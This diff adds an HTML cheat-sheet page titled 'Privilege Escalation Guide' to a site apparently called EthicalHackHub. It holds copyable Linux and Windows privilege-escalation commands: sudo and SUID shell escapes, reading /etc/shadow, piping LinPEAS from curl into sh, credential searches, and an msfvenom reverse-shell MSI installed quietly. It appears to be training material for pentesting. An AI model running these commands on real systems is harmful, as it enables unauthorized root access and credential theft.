@@ -1,0 +1,816 @@
+<!DOCTYPE html>
+<html lang="en">
+
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Privilege Escalation Guide - EthicalHackHub</title>
+    <link rel="stylesheet" href="styles.css">
+    <style>
+        .privesc-hero {
+            background: linear-gradient(135deg, #0a0a0a 0%, #1a1a2e 30%, #2e1a1a 70%, #1a1a2e 100%);
+            padding: 4rem 2rem;
+            text-align: center;
+            border-bottom: 1px solid #333;
+        }
+
+        .privesc-hero h1 {
+            font-size: 3rem;
+            background: linear-gradient(135deg, #ff4757, #feca57, #00ff87);
+            -webkit-background-clip: text;
+            -webkit-text-fill-color: transparent;
+            background-clip: text;
+            margin-bottom: 0.75rem;
+        }
+
+        .privesc-container {
+            max-width: 1100px;
+            margin: 0 auto;
+            padding: 2rem;
+        }
+
+        .os-tabs {
+            display: flex;
+            justify-content: center;
+            gap: 1rem;
+            margin-bottom: 2rem;
+        }
+
+        .os-tab {
+            padding: 1rem 2rem;
+            background: rgba(255, 255, 255, 0.05);
+            border: 2px solid #333;
+            border-radius: 12px;
+            color: #aaa;
+            cursor: pointer;
+            font-size: 1rem;
+            font-weight: 600;
+            transition: all 0.2s;
+            display: flex;
+            align-items: center;
+            gap: 0.5rem;
+        }
+
+        .os-tab:hover {
+            border-color: #666;
+        }
+
+        .os-tab.active.linux {
+            background: rgba(254, 202, 87, 0.1);
+            border-color: #feca57;
+            color: #feca57;
+        }
+
+        .os-tab.active.windows {
+            background: rgba(0, 229, 255, 0.1);
+            border-color: #00e5ff;
+            color: #00e5ff;
+        }
+
+        .os-content {
+            display: none;
+        }
+
+        .os-content.active {
+            display: block;
+        }
+
+        .category {
+            background: linear-gradient(145deg, #1a1a2e, #16213e);
+            border: 1px solid #333;
+            border-radius: 16px;
+            margin-bottom: 1.5rem;
+            overflow: hidden;
+        }
+
+        .category-header {
+            background: rgba(255, 71, 87, 0.1);
+            padding: 1rem 1.5rem;
+            cursor: pointer;
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+        }
+
+        .category-header:hover {
+            background: rgba(255, 71, 87, 0.15);
+        }
+
+        .category.linux .category-header {
+            background: rgba(254, 202, 87, 0.1);
+        }
+
+        .category.linux .category-header:hover {
+            background: rgba(254, 202, 87, 0.15);
+        }
+
+        .category.windows .category-header {
+            background: rgba(0, 229, 255, 0.1);
+        }
+
+        .category.windows .category-header:hover {
+            background: rgba(0, 229, 255, 0.15);
+        }
+
+        .category-title {
+            color: #fff;
+            font-size: 1.1rem;
+            font-weight: 600;
+            display: flex;
+            align-items: center;
+            gap: 0.75rem;
+        }
+
+        .toggle-icon {
+            color: #666;
+            transition: transform 0.3s;
+        }
+
+        .category.open .toggle-icon {
+            transform: rotate(180deg);
+        }
+
+        .category-content {
+            max-height: 0;
+            overflow: hidden;
+            transition: max-height 0.3s ease;
+        }
+
+        .category.open .category-content {
+            max-height: 5000px;
+        }
+
+        .category-body {
+            padding: 1.5rem;
+        }
+
+        .cmd-block {
+            background: #0d1117;
+            border: 1px solid #333;
+            border-radius: 8px;
+            margin-bottom: 1rem;
+            overflow: hidden;
+        }
+
+        .cmd-header {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            padding: 0.75rem 1rem;
+            background: rgba(0, 0, 0, 0.3);
+            border-bottom: 1px solid #333;
+        }
+
+        .cmd-title {
+            color: #00e5ff;
+            font-size: 0.9rem;
+            font-weight: 600;
+        }
+
+        .copy-btn {
+            background: rgba(0, 255, 135, 0.2);
+            border: none;
+            border-radius: 4px;
+            color: #00ff87;
+            padding: 0.375rem 0.75rem;
+            cursor: pointer;
+            font-size: 0.75rem;
+        }
+
+        .cmd-code {
+            padding: 1rem;
+            font-family: 'Consolas', 'Monaco', monospace;
+            font-size: 0.85rem;
+            color: #00ff87;
+            overflow-x: auto;
+        }
+
+        .cmd-desc {
+            padding: 0.75rem 1rem;
+            background: rgba(255, 255, 255, 0.02);
+            border-top: 1px solid #333;
+            color: #888;
+            font-size: 0.85rem;
+        }
+
+        .info-box {
+            background: rgba(0, 229, 255, 0.1);
+            border: 1px solid rgba(0, 229, 255, 0.3);
+            border-radius: 8px;
+            padding: 1rem;
+            margin: 1rem 0;
+        }
+
+        .info-box h4 {
+            color: #00e5ff;
+            margin: 0 0 0.5rem;
+            font-size: 0.9rem;
+        }
+
+        .info-box p,
+        .info-box ul {
+            color: #aaa;
+            margin: 0;
+            font-size: 0.85rem;
+        }
+
+        .info-box ul {
+            padding-left: 1.25rem;
+            margin-top: 0.5rem;
+        }
+
+        .info-box li {
+            margin-bottom: 0.25rem;
+        }
+
+        .warning-box {
+            background: rgba(255, 71, 87, 0.1);
+            border: 1px solid rgba(255, 71, 87, 0.3);
+            border-radius: 8px;
+            padding: 1rem;
+            margin: 1rem 0;
+        }
+
+        .warning-box h4 {
+            color: #ff6b6b;
+            margin: 0 0 0.5rem;
+        }
+
+        .warning-box p {
+            color: #aaa;
+            margin: 0;
+            font-size: 0.85rem;
+        }
+
+        .tools-grid {
+            display: grid;
+            grid-template-columns: repeat(auto-fit, minmax(300px, 1fr));
+            gap: 1rem;
+            margin-top: 1rem;
+        }
+
+        .tool-card {
+            background: #0d1117;
+            border: 1px solid #333;
+            border-radius: 8px;
+            padding: 1rem;
+        }
+
+        .tool-card h4 {
+            color: #feca57;
+            margin: 0 0 0.5rem;
+        }
+
+        .tool-card p {
+            color: #888;
+            margin: 0 0 0.75rem;
+            font-size: 0.85rem;
+        }
+
+        .tool-card code {
+            display: block;
+            background: rgba(0, 255, 135, 0.1);
+            padding: 0.5rem;
+            border-radius: 4px;
+            color: #00ff87;
+            font-size: 0.8rem;
+        }
+
+        @media (max-width: 768px) {
+            .privesc-hero h1 {
+                font-size: 2rem;
+            }
+
+            .os-tabs {
+                flex-direction: column;
+            }
+        }
+    </style>
+</head>
+
+<body>
+    <header class="header">
+        <nav class="nav-container">
+            <a href="index.html" class="logo">🔥 EthicalHackHub</a>
+            <div class="nav-links">
+                <a href="index.html">Home</a>
+                <a href="dashboard.html">Dashboard</a>
+                <a href="privesc-guide.html" class="active">PrivEsc</a>
+                <a href="login.html" class="btn-login">Login</a>
+            </div>
+        </nav>
+    </header>
+
+    <section class="privesc-hero">
+        <h1>👑 Privilege Escalation Guide</h1>
+        <p style="color: #aaa; max-width: 600px; margin: 0 auto;">Complete reference for Linux and Windows privilege
+            escalation techniques.</p>
+    </section>
+
+    <div class="privesc-container">
+        <!-- OS Tabs -->
+        <div class="os-tabs">
+            <button class="os-tab linux active" onclick="switchOS('linux')">🐧 Linux</button>
+            <button class="os-tab windows" onclick="switchOS('windows')">🪟 Windows</button>
+        </div>
+
+        <!-- Linux Content -->
+        <div class="os-content active" id="linux-content">
+
+            <!-- System Enumeration -->
+            <div class="category linux open" onclick="toggleCategory(this)">
+                <div class="category-header">
+                    <span class="category-title">🔍 System Enumeration</span>
+                    <span class="toggle-icon">▼</span>
+                </div>
+                <div class="category-content">
+                    <div class="category-body">
+                        <div class="cmd-block">
+                            <div class="cmd-header">
+                                <span class="cmd-title">Kernel & OS Info</span>
+                                <button class="copy-btn" onclick="copyCmd(this, event)">📋 Copy</button>
+                            </div>
+                            <div class="cmd-code">uname -a
+                                cat /etc/*release
+                                cat /etc/issue
+                                hostname</div>
+                        </div>
+
+                        <div class="cmd-block">
+                            <div class="cmd-header">
+                                <span class="cmd-title">User Information</span>
+                                <button class="copy-btn" onclick="copyCmd(this, event)">📋 Copy</button>
+                            </div>
+                            <div class="cmd-code">id
+                                whoami
+                                cat /etc/passwd
+                                cat /etc/shadow # if readable
+                                cat /etc/group</div>
+                        </div>
+
+                        <div class="cmd-block">
+                            <div class="cmd-header">
+                                <span class="cmd-title">Network Information</span>
+                                <button class="copy-btn" onclick="copyCmd(this, event)">📋 Copy</button>
+                            </div>
+                            <div class="cmd-code">ip a
+                                ifconfig
+                                netstat -tulpn
+                                ss -tulpn
+                                cat /etc/hosts
+                                route -n</div>
+                        </div>
+                    </div>
+                </div>
+            </div>
+
+            <!-- SUID/SGID -->
+            <div class="category linux" onclick="toggleCategory(this)">
+                <div class="category-header">
+                    <span class="category-title">🔐 SUID/SGID Binaries</span>
+                    <span class="toggle-icon">▼</span>
+                </div>
+                <div class="category-content">
+                    <div class="category-body">
+                        <div class="cmd-block">
+                            <div class="cmd-header">
+                                <span class="cmd-title">Find SUID Binaries</span>
+                                <button class="copy-btn" onclick="copyCmd(this, event)">📋 Copy</button>
+                            </div>
+                            <div class="cmd-code">find / -perm -4000 -type f 2>/dev/null
+                                find / -perm -u=s -type f 2>/dev/null</div>
+                            <div class="cmd-desc">Look for unusual SUID binaries - check GTFOBins for exploitation</div>
+                        </div>
+
+                        <div class="cmd-block">
+                            <div class="cmd-header">
+                                <span class="cmd-title">Find SGID Binaries</span>
+                                <button class="copy-btn" onclick="copyCmd(this, event)">📋 Copy</button>
+                            </div>
+                            <div class="cmd-code">find / -perm -2000 -type f 2>/dev/null
+                                find / -perm -g=s -type f 2>/dev/null</div>
+                        </div>
+
+                        <div class="info-box">
+                            <h4>🎯 Common Exploitable SUID Binaries</h4>
+                            <ul>
+                                <li><code>nmap --interactive</code> → <code>!sh</code></li>
+                                <li><code>vim</code> → <code>:!sh</code></li>
+                                <li><code>find</code> → <code>find . -exec /bin/sh \;</code></li>
+                                <li><code>python</code> → <code>python -c 'import os; os.system("/bin/sh")'</code></li>
+                            </ul>
+                        </div>
+                    </div>
+                </div>
+            </div>
+
+            <!-- Sudo -->
+            <div class="category linux" onclick="toggleCategory(this)">
+                <div class="category-header">
+                    <span class="category-title">🔑 Sudo Exploitation</span>
+                    <span class="toggle-icon">▼</span>
+                </div>
+                <div class="category-content">
+                    <div class="category-body">
+                        <div class="cmd-block">
+                            <div class="cmd-header">
+                                <span class="cmd-title">Check Sudo Permissions</span>
+                                <button class="copy-btn" onclick="copyCmd(this, event)">📋 Copy</button>
+                            </div>
+                            <div class="cmd-code">sudo -l
+                                cat /etc/sudoers # if readable</div>
+                        </div>
+
+                        <div class="cmd-block">
+                            <div class="cmd-header">
+                                <span class="cmd-title">Common Sudo Exploits</span>
+                                <button class="copy-btn" onclick="copyCmd(this, event)">📋 Copy</button>
+                            </div>
+                            <div class="cmd-code"># vim
+                                sudo vim -c ':!/bin/sh'
+
+                                # less
+                                sudo less /etc/passwd
+                                !/bin/sh
+
+                                # awk
+                                sudo awk 'BEGIN {system("/bin/sh")}'
+
+                                # find
+                                sudo find /home -exec /bin/sh \;
+
+                                # python
+                                sudo python -c 'import os; os.system("/bin/sh")'
+
+                                # perl
+                                sudo perl -e 'exec "/bin/sh";'</div>
+                        </div>
+
+                        <div class="warning-box">
+                            <h4>⚠️ CVE-2021-3156 (Baron Samedit)</h4>
+                            <p>Sudo versions before 1.9.5p2 are vulnerable to heap overflow. Check:
+                                <code>sudo --version</code></p>
+                        </div>
+                    </div>
+                </div>
+            </div>
+
+            <!-- Cron Jobs -->
+            <div class="category linux" onclick="toggleCategory(this)">
+                <div class="category-header">
+                    <span class="category-title">⏰ Cron Jobs</span>
+                    <span class="toggle-icon">▼</span>
+                </div>
+                <div class="category-content">
+                    <div class="category-body">
+                        <div class="cmd-block">
+                            <div class="cmd-header">
+                                <span class="cmd-title">Find Cron Jobs</span>
+                                <button class="copy-btn" onclick="copyCmd(this, event)">📋 Copy</button>
+                            </div>
+                            <div class="cmd-code">cat /etc/crontab
+                                ls -la /etc/cron.*
+                                cat /var/spool/cron/crontabs/*
+                                crontab -l
+                                systemctl list-timers</div>
+                        </div>
+
+                        <div class="info-box">
+                            <h4>🎯 Exploitation Methods</h4>
+                            <ul>
+                                <li>Writable cron scripts - add reverse shell</li>
+                                <li>PATH hijacking - create malicious binary in writable PATH</li>
+                                <li>Wildcard injection (* in tar, rsync commands)</li>
+                            </ul>
+                        </div>
+                    </div>
+                </div>
+            </div>
+
+            <!-- Capabilities -->
+            <div class="category linux" onclick="toggleCategory(this)">
+                <div class="category-header">
+                    <span class="category-title">🎖️ Capabilities</span>
+                    <span class="toggle-icon">▼</span>
+                </div>
+                <div class="category-content">
+                    <div class="category-body">
+                        <div class="cmd-block">
+                            <div class="cmd-header">
+                                <span class="cmd-title">Find Binaries with Capabilities</span>
+                                <button class="copy-btn" onclick="copyCmd(this, event)">📋 Copy</button>
+                            </div>
+                            <div class="cmd-code">getcap -r / 2>/dev/null</div>
+                            <div class="cmd-desc">Look for cap_setuid, cap_setgid, cap_net_raw, etc.</div>
+                        </div>
+
+                        <div class="cmd-block">
+                            <div class="cmd-header">
+                                <span class="cmd-title">Python with cap_setuid</span>
+                                <button class="copy-btn" onclick="copyCmd(this, event)">📋 Copy</button>
+                            </div>
+                            <div class="cmd-code">python3 -c 'import os; os.setuid(0); os.system("/bin/bash")'</div>
+                        </div>
+                    </div>
+                </div>
+            </div>
+
+            <!-- Automated Tools -->
+            <div class="category linux" onclick="toggleCategory(this)">
+                <div class="category-header">
+                    <span class="category-title">🛠️ Automated Enumeration Tools</span>
+                    <span class="toggle-icon">▼</span>
+                </div>
+                <div class="category-content">
+                    <div class="category-body">
+                        <div class="tools-grid">
+                            <div class="tool-card">
+                                <h4>LinPEAS</h4>
+                                <p>Most comprehensive Linux enumeration script</p>
+                                <code>curl -L https://github.com/carlospolop/PEASS-ng/releases/latest/download/linpeas.sh | sh</code>
+                            </div>
+                            <div class="tool-card">
+                                <h4>LinEnum</h4>
+                                <p>Classic Linux enumeration script</p>
+                                <code>./LinEnum.sh -t</code>
+                            </div>
+                            <div class="tool-card">
+                                <h4>Linux Smart Enumeration</h4>
+                                <p>Modern enumeration with levels</p>
+                                <code>./lse.sh -l 2</code>
+                            </div>
+                            <div class="tool-card">
+                                <h4>pspy</h4>
+                                <p>Monitor processes without root</p>
+                                <code>./pspy64</code>
+                            </div>
+                        </div>
+                    </div>
+                </div>
+            </div>
+        </div>
+
+        <!-- Windows Content -->
+        <div class="os-content" id="windows-content">
+
+            <!-- System Enumeration -->
+            <div class="category windows open" onclick="toggleCategory(this)">
+                <div class="category-header">
+                    <span class="category-title">🔍 System Enumeration</span>
+                    <span class="toggle-icon">▼</span>
+                </div>
+                <div class="category-content">
+                    <div class="category-body">
+                        <div class="cmd-block">
+                            <div class="cmd-header">
+                                <span class="cmd-title">System Info</span>
+                                <button class="copy-btn" onclick="copyCmd(this, event)">📋 Copy</button>
+                            </div>
+                            <div class="cmd-code">systeminfo
+                                hostname
+                                whoami /all
+                                net user
+                                net localgroup administrators</div>
+                        </div>
+
+                        <div class="cmd-block">
+                            <div class="cmd-header">
+                                <span class="cmd-title">PowerShell - Detailed Info</span>
+                                <button class="copy-btn" onclick="copyCmd(this, event)">📋 Copy</button>
+                            </div>
+                            <div class="cmd-code">Get-ComputerInfo
+                                [System.Environment]::OSVersion.Version
+                                Get-LocalUser
+                                Get-LocalGroupMember Administrators</div>
+                        </div>
+
+                        <div class="cmd-block">
+                            <div class="cmd-header">
+                                <span class="cmd-title">Network Information</span>
+                                <button class="copy-btn" onclick="copyCmd(this, event)">📋 Copy</button>
+                            </div>
+                            <div class="cmd-code">ipconfig /all
+                                netstat -ano
+                                route print
+                                arp -a</div>
+                        </div>
+                    </div>
+                </div>
+            </div>
+
+            <!-- Token Impersonation -->
+            <div class="category windows" onclick="toggleCategory(this)">
+                <div class="category-header">
+                    <span class="category-title">🎭 Token Impersonation</span>
+                    <span class="toggle-icon">▼</span>
+                </div>
+                <div class="category-content">
+                    <div class="category-body">
+                        <div class="cmd-block">
+                            <div class="cmd-header">
+                                <span class="cmd-title">Check Privileges</span>
+                                <button class="copy-btn" onclick="copyCmd(this, event)">📋 Copy</button>
+                            </div>
+                            <div class="cmd-code">whoami /priv</div>
+                            <div class="cmd-desc">Look for: SeImpersonatePrivilege, SeAssignPrimaryTokenPrivilege</div>
+                        </div>
+
+                        <div class="info-box">
+                            <h4>🎯 Potato Attacks (Service Account with SeImpersonate)</h4>
+                            <ul>
+                                <li><strong>JuicyPotato</strong> - Works on Windows 7-10, Server 2008-2016</li>
+                                <li><strong>RoguePotato</strong> - Works on Windows 10 1809+, Server 2019</li>
+                                <li><strong>PrintSpoofer</strong> - Works on Windows 10, Server 2016/2019</li>
+                                <li><strong>GodPotato</strong> - Works on all Windows versions</li>
+                            </ul>
+                        </div>
+
+                        <div class="cmd-block">
+                            <div class="cmd-header">
+                                <span class="cmd-title">PrintSpoofer Example</span>
+                                <button class="copy-btn" onclick="copyCmd(this, event)">📋 Copy</button>
+                            </div>
+                            <div class="cmd-code">PrintSpoofer.exe -i -c cmd</div>
+                        </div>
+                    </div>
+                </div>
+            </div>
+
+            <!-- Unquoted Service Paths -->
+            <div class="category windows" onclick="toggleCategory(this)">
+                <div class="category-header">
+                    <span class="category-title">📁 Unquoted Service Paths</span>
+                    <span class="toggle-icon">▼</span>
+                </div>
+                <div class="category-content">
+                    <div class="category-body">
+                        <div class="cmd-block">
+                            <div class="cmd-header">
+                                <span class="cmd-title">Find Vulnerable Services</span>
+                                <button class="copy-btn" onclick="copyCmd(this, event)">📋 Copy</button>
+                            </div>
+                            <div class="cmd-code">wmic service get name,displayname,pathname,startmode | findstr /i
+                                "auto" | findstr /i /v "c:\windows"</div>
+                        </div>
+
+                        <div class="cmd-block">
+                            <div class="cmd-header">
+                                <span class="cmd-title">PowerShell - Find Unquoted Paths</span>
+                                <button class="copy-btn" onclick="copyCmd(this, event)">📋 Copy</button>
+                            </div>
+                            <div class="cmd-code">Get-WmiObject win32_service | Select-Object Name, PathName |
+                                Where-Object {$_.PathName -notlike "C:\Windows*" -and $_.PathName -notlike '"*'}</div>
+                        </div>
+
+                        <div class="info-box">
+                            <h4>📌 Exploitation Steps</h4>
+                            <ul>
+                                <li>Find unquoted path: C:\Program Files\Some App\service.exe</li>
+                                <li>Create malicious: C:\Program.exe or C:\Program Files\Some.exe</li>
+                                <li>Restart service or reboot</li>
+                            </ul>
+                        </div>
+                    </div>
+                </div>
+            </div>
+
+            <!-- AlwaysInstallElevated -->
+            <div class="category windows" onclick="toggleCategory(this)">
+                <div class="category-header">
+                    <span class="category-title">📦 AlwaysInstallElevated</span>
+                    <span class="toggle-icon">▼</span>
+                </div>
+                <div class="category-content">
+                    <div class="category-body">
+                        <div class="cmd-block">
+                            <div class="cmd-header">
+                                <span class="cmd-title">Check Registry</span>
+                                <button class="copy-btn" onclick="copyCmd(this, event)">📋 Copy</button>
+                            </div>
+                            <div class="cmd-code">reg query HKLM\SOFTWARE\Policies\Microsoft\Windows\Installer /v
+                                AlwaysInstallElevated
+                                reg query HKCU\SOFTWARE\Policies\Microsoft\Windows\Installer /v AlwaysInstallElevated
+                            </div>
+                            <div class="cmd-desc">If both return 1, you can install MSI as SYSTEM</div>
+                        </div>
+
+                        <div class="cmd-block">
+                            <div class="cmd-header">
+                                <span class="cmd-title">Create Malicious MSI</span>
+                                <button class="copy-btn" onclick="copyCmd(this, event)">📋 Copy</button>
+                            </div>
+                            <div class="cmd-code">msfvenom -p windows/x64/shell_reverse_tcp LHOST=10.10.14.1 LPORT=4444
+                                -f msi > shell.msi
+                                msiexec /quiet /qn /i shell.msi</div>
+                        </div>
+                    </div>
+                </div>
+            </div>
+
+            <!-- Stored Credentials -->
+            <div class="category windows" onclick="toggleCategory(this)">
+                <div class="category-header">
+                    <span class="category-title">🔐 Stored Credentials</span>
+                    <span class="toggle-icon">▼</span>
+                </div>
+                <div class="category-content">
+                    <div class="category-body">
+                        <div class="cmd-block">
+                            <div class="cmd-header">
+                                <span class="cmd-title">Search for Passwords</span>
+                                <button class="copy-btn" onclick="copyCmd(this, event)">📋 Copy</button>
+                            </div>
+                            <div class="cmd-code">findstr /si password *.txt *.ini *.config *.xml
+                                reg query HKLM /f password /t REG_SZ /s
+                                reg query HKCU /f password /t REG_SZ /s</div>
+                        </div>
+
+                        <div class="cmd-block">
+                            <div class="cmd-header">
+                                <span class="cmd-title">Saved Credentials</span>
+                                <button class="copy-btn" onclick="copyCmd(this, event)">📋 Copy</button>
+                            </div>
+                            <div class="cmd-code">cmdkey /list
+                                runas /savecred /user:Administrator cmd.exe</div>
+                        </div>
+
+                        <div class="cmd-block">
+                            <div class="cmd-header">
+                                <span class="cmd-title">Interesting Files</span>
+                                <button class="copy-btn" onclick="copyCmd(this, event)">📋 Copy</button>
+                            </div>
+                            <div class="cmd-code">type C:\Unattend.xml
+                                type C:\Windows\Panther\Unattend.xml
+                                type C:\Windows\system32\sysprep\sysprep.xml
+                                type %APPDATA%\Microsoft\Windows\PowerShell\PSReadLine\ConsoleHost_history.txt</div>
+                        </div>
+                    </div>
+                </div>
+            </div>
+
+            <!-- Automated Tools -->
+            <div class="category windows" onclick="toggleCategory(this)">
+                <div class="category-header">
+                    <span class="category-title">🛠️ Automated Enumeration Tools</span>
+                    <span class="toggle-icon">▼</span>
+                </div>
+                <div class="category-content">
+                    <div class="category-body">
+                        <div class="tools-grid">
+                            <div class="tool-card">
+                                <h4>WinPEAS</h4>
+                                <p>Most comprehensive Windows enumeration</p>
+                                <code>.\winPEASx64.exe</code>
+                            </div>
+                            <div class="tool-card">
+                                <h4>PowerUp</h4>
+                                <p>PowerShell privesc helper</p>
+                                <code>Import-Module .\PowerUp.ps1; Invoke-AllChecks</code>
+                            </div>
+                            <div class="tool-card">
+                                <h4>Seatbelt</h4>
+                                <p>C# security checks</p>
+                                <code>.\Seatbelt.exe -group=all</code>
+                            </div>
+                            <div class="tool-card">
+                                <h4>SharpUp</h4>
+                                <p>C# port of PowerUp</p>
+                                <code>.\SharpUp.exe</code>
+                            </div>
+                        </div>
+                    </div>
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <footer
+        style="background: #0d1117; padding: 2rem; text-align: center; border-top: 1px solid #333; margin-top: 2rem;">
+        <p style="color: #666;">© 2026 EthicalHackHub. Escalate Responsibly! 👑</p>
+    </footer>
+
+    <script>
+        function switchOS(os) {
+            document.querySelectorAll('.os-tab').forEach(t => t.classList.remove('active'));
+            document.querySelectorAll('.os-content').forEach(c => c.classList.remove('active'));
+
+            document.querySelector(`.os-tab.${os}`).classList.add('active');
+            document.getElementById(`${os}-content`).classList.add('active');
+        }
+
+        function toggleCategory(cat) {
+            if (event.target.classList.contains('copy-btn')) return;
+            cat.classList.toggle('open');
+        }
+
+        function copyCmd(btn, e) {
+            e.stopPropagation();
+            const code = btn.closest('.cmd-block').querySelector('.cmd-code').textContent;
+            navigator.clipboard.writeText(code);
+            btn.textContent = '✅ Copied!';
+            setTimeout(() => { btn.textContent = '📋 Copy'; }, 2000);
+        }
+    </script>
+</body>
+
+</html>
